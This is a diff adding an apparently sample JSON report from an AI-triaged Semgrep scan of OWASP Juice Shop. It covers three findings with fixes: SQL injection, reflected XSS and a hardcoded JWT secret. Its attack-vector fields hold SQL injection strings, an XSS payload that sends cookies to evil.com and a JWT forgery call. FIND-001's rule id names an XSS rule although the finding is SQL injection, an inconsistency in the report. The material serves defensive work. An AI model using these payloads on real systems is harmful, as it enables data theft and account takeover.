@@ -1,0 +1,191 @@
+{
+  "metadata": {
+    "pipeline_version": "1.0.0",
+    "scan_id": "scan-a1b2c3d4-e5f6-7890-abcd-ef1234567890",
+    "repository": {
+      "url": "https://github.com/juice-shop/juice-shop",
+      "branch": "main",
+      "commit_sha": "8f4e2d1a3b5c6e7f8a9b0c1d2e3f4a5b6c7d8e9f",
+      "cloned_at": "2026-05-28T12:00:00Z"
+    },
+    "scan_started_at": "2026-05-28T12:00:05Z",
+    "scan_completed_at": "2026-05-28T12:03:47Z",
+    "duration_seconds": 222,
+    "files_scanned": 87,
+    "semgrep_rules_applied": 342
+  },
+  "findings": [
+    {
+      "id": "FIND-001",
+      "semgrep_rule_id": "javascript.express.security.audit.xss.mustache-escape",
+      "title": "SQL Injection in Product Search",
+      "severity": "CRITICAL",
+      "confidence": 95,
+      "file": "routes/search.ts",
+      "line_start": 42,
+      "line_end": 48,
+      "code_snippet": "const query = `SELECT * FROM Products WHERE name LIKE '%${req.query.q}%'`;",
+      "cwe": "CWE-89",
+      "owasp": "A03:2021 - Injection",
+      "ai_triage": {
+        "openai": {
+          "model": "gpt-4.1-mini",
+          "verdict": "TRUE_POSITIVE",
+          "confidence": 97,
+          "reasoning": "User input from req.query.q is directly interpolated into a SQL query string using template literals. No parameterized queries or input sanitization is applied. An attacker can inject arbitrary SQL by manipulating the 'q' query parameter, potentially extracting or modifying all database records.",
+          "impact_assessment": "Critical - Full database compromise possible. Attacker can read, modify, or delete any data.",
+          "attack_vector": "GET /rest/products/search?q=' OR 1=1--",
+          "analysis_duration_ms": 2340
+        },
+        "anthropic": {
+          "model": "claude-sonnet-4-20250514",
+          "verdict": "TRUE_POSITIVE",
+          "confidence": 98,
+          "reasoning": "This is a classic SQL injection vulnerability. The user-supplied query parameter 'q' flows directly into a SQL query via string interpolation without any sanitization or parameterization. The Express route handler receives untrusted input and uses it to construct a dynamic SQL query. This pattern is exploitable via standard SQL injection techniques.",
+          "impact_assessment": "Critical - Allows unauthorized access to the entire database, including user credentials, payment information, and admin accounts.",
+          "attack_vector": "GET /rest/products/search?q=%27%20UNION%20SELECT%20*%20FROM%20Users--",
+          "analysis_duration_ms": 1890
+        }
+      },
+      "consensus": {
+        "final_verdict": "TRUE_POSITIVE",
+        "agreement": true,
+        "combined_confidence": 97,
+        "resolution_method": "UNANIMOUS"
+      },
+      "fix": {
+        "strategy": "Use parameterized queries with sequelize ORM",
+        "diff": "--- a/routes/search.ts\n+++ b/routes/search.ts\n@@ -42,7 +42,10 @@\n-  const query = `SELECT * FROM Products WHERE name LIKE '%${req.query.q}%'`;\n-  const results = await sequelize.query(query);\n+  const searchTerm = `%${req.query.q}%`;\n+  const results = await sequelize.query(\n+    'SELECT * FROM Products WHERE name LIKE :search',\n+    { replacements: { search: searchTerm }, type: QueryTypes.SELECT }\n+  );",
+        "generated_at": "2026-05-28T12:02:30Z"
+      },
+      "verification": {
+        "status": "PASSED",
+        "re_scan_clean": true,
+        "syntax_valid": true,
+        "tests_pass": true,
+        "verified_at": "2026-05-28T12:03:15Z"
+      }
+    },
+    {
+      "id": "FIND-002",
+      "semgrep_rule_id": "javascript.browser.security.insufficient-output-encoding.insufficient-output-encoding",
+      "title": "Reflected XSS in Error Handler",
+      "severity": "HIGH",
+      "confidence": 88,
+      "file": "routes/errorHandler.ts",
+      "line_start": 15,
+      "line_end": 19,
+      "code_snippet": "res.send(`<h1>Error</h1><p>${req.query.message}</p>`);",
+      "cwe": "CWE-79",
+      "owasp": "A03:2021 - Injection",
+      "ai_triage": {
+        "openai": {
+          "model": "gpt-4.1-mini",
+          "verdict": "TRUE_POSITIVE",
+          "confidence": 92,
+          "reasoning": "User-supplied input from req.query.message is rendered directly into HTML without encoding. An attacker can inject script tags to execute arbitrary JavaScript in victims' browsers.",
+          "impact_assessment": "High - Session hijacking, credential theft, defacement possible.",
+          "attack_vector": "GET /error?message=<script>document.location='https://evil.com/?c='+document.cookie</script>",
+          "analysis_duration_ms": 1950
+        },
+        "anthropic": {
+          "model": "claude-sonnet-4-20250514",
+          "verdict": "TRUE_POSITIVE",
+          "confidence": 90,
+          "reasoning": "The error handler interpolates user input directly into an HTML response. The 'message' query parameter is not HTML-encoded before being placed into the response body, creating a reflected XSS vulnerability. Any HTML or JavaScript in the message parameter will be executed in the browser context.",
+          "impact_assessment": "High - Enables client-side attacks including session hijacking and phishing.",
+          "attack_vector": "GET /error?message=<img src=x onerror=alert(document.cookie)>",
+          "analysis_duration_ms": 1720
+        }
+      },
+      "consensus": {
+        "final_verdict": "TRUE_POSITIVE",
+        "agreement": true,
+        "combined_confidence": 91,
+        "resolution_method": "UNANIMOUS"
+      },
+      "fix": {
+        "strategy": "Apply HTML entity encoding to user input",
+        "diff": "--- a/routes/errorHandler.ts\n+++ b/routes/errorHandler.ts\n@@ -12,3 +12,5 @@\n+import { encode } from 'html-entities';\n+\n@@ -15,1 +17,2 @@\n-  res.send(`<h1>Error</h1><p>${req.query.message}</p>`);\n+  const safeMessage = encode(String(req.query.message || 'Unknown error'));\n+  res.send(`<h1>Error</h1><p>${safeMessage}</p>`);",
+        "generated_at": "2026-05-28T12:02:45Z"
+      },
+      "verification": {
+        "status": "PASSED",
+        "re_scan_clean": true,
+        "syntax_valid": true,
+        "tests_pass": true,
+        "verified_at": "2026-05-28T12:03:25Z"
+      }
+    },
+    {
+      "id": "FIND-003",
+      "semgrep_rule_id": "generic.secrets.security.detected-generic-api-key",
+      "title": "Hardcoded JWT Secret",
+      "severity": "MEDIUM",
+      "confidence": 82,
+      "file": "lib/insecurity.ts",
+      "line_start": 8,
+      "line_end": 8,
+      "code_snippet": "const jwtSecret = 'th1s_1s_th3_uns4f3_d3f4ult_jwt_s3cr3t';",
+      "cwe": "CWE-798",
+      "owasp": "A07:2021 - Identification and Authentication Failures",
+      "ai_triage": {
+        "openai": {
+          "model": "gpt-4.1-mini",
+          "verdict": "TRUE_POSITIVE",
+          "confidence": 85,
+          "reasoning": "A hardcoded JWT secret is present in the source code. While this appears to be an intentionally vulnerable application, in a real application this would allow any attacker with source code access to forge valid JWT tokens and impersonate any user.",
+          "impact_assessment": "Medium - Token forgery enabling authentication bypass. Impact depends on token usage scope.",
+          "attack_vector": "Forge JWT with: jwt.sign({id:1,role:'admin'}, 'th1s_1s_th3_uns4f3_d3f4ult_jwt_s3cr3t')",
+          "analysis_duration_ms": 1680
+        },
+        "anthropic": {
+          "model": "claude-sonnet-4-20250514",
+          "verdict": "TRUE_POSITIVE",
+          "confidence": 87,
+          "reasoning": "The JWT signing secret is hardcoded as a string literal. This secret is used throughout the application for token generation and validation. An attacker who discovers this value can create valid authentication tokens for any user, including administrators. The secret should be loaded from environment variables.",
+          "impact_assessment": "Medium to High - Complete authentication bypass through token forgery.",
+          "attack_vector": "Use the known secret to sign arbitrary JWT payloads via jwt.io or any JWT library.",
+          "analysis_duration_ms": 1540
+        }
+      },
+      "consensus": {
+        "final_verdict": "TRUE_POSITIVE",
+        "agreement": true,
+        "combined_confidence": 86,
+        "resolution_method": "UNANIMOUS"
+      },
+      "fix": {
+        "strategy": "Move secret to environment variable with secure default",
+        "diff": "--- a/lib/insecurity.ts\n+++ b/lib/insecurity.ts\n@@ -8,1 +8,5 @@\n-const jwtSecret = 'th1s_1s_th3_uns4f3_d3f4ult_jwt_s3cr3t';\n+const jwtSecret = process.env.JWT_SECRET;\n+if (!jwtSecret) {\n+  throw new Error('JWT_SECRET environment variable is required');\n+}",
+        "generated_at": "2026-05-28T12:03:00Z"
+      },
+      "verification": {
+        "status": "PASSED",
+        "re_scan_clean": true,
+        "syntax_valid": true,
+        "tests_pass": true,
+        "verified_at": "2026-05-28T12:03:35Z"
+      }
+    }
+  ],
+  "summary": {
+    "total_semgrep_findings": 12,
+    "ai_triaged": 12,
+    "true_positives": 3,
+    "false_positives": 7,
+    "needs_review": 2,
+    "auto_fixes_generated": 3,
+    "auto_fixes_verified": 3,
+    "severity_breakdown": {
+      "CRITICAL": 1,
+      "HIGH": 1,
+      "MEDIUM": 1,
+      "LOW": 0,
+      "INFO": 0
+    },
+    "risk_score": 82,
+    "risk_level": "HIGH",
+    "ai_agreement_rate": 0.92
+  }
+}
